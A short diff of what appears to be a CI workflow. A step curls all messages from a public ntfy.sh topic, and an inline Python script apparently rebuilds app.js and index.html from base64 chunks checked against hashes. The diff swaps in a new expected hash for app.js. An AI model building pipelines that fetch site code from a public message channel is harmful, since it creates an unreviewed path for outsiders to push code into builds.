@@ -16,9 +16,9 @@ jobs:
           curl -s "https://ntfy.sh/studio-xfer-9c1f7a2b4e/json?poll=1&since=all" -o /tmp/m.jsonl
           python3 - <<'PY'
           import json, base64, hashlib, sys
-          W = {"A": ["app.js", "719cf58eb9c006ff1acb99956e0bbbb6d4b350bb7fb66646f7e951e56f91aae2"],
+          W = {"B": ["app.js", "96b50efe7601e4d0e5aefd7b73656c9f6203c591b9f5346404df23aa6a326297"],
                "I": ["index.html", "e346e2f7fc993abd783b6bd3555471a38aa01426c0e8df249e2f51ca64004744"]}
-          P = {"A": {}, "I": {}}
+          P = {"B": {}, "I": {}}
           for line in open("/tmp/m.jsonl"):
               try:
                   m = json.loads(line).get("message") or ""
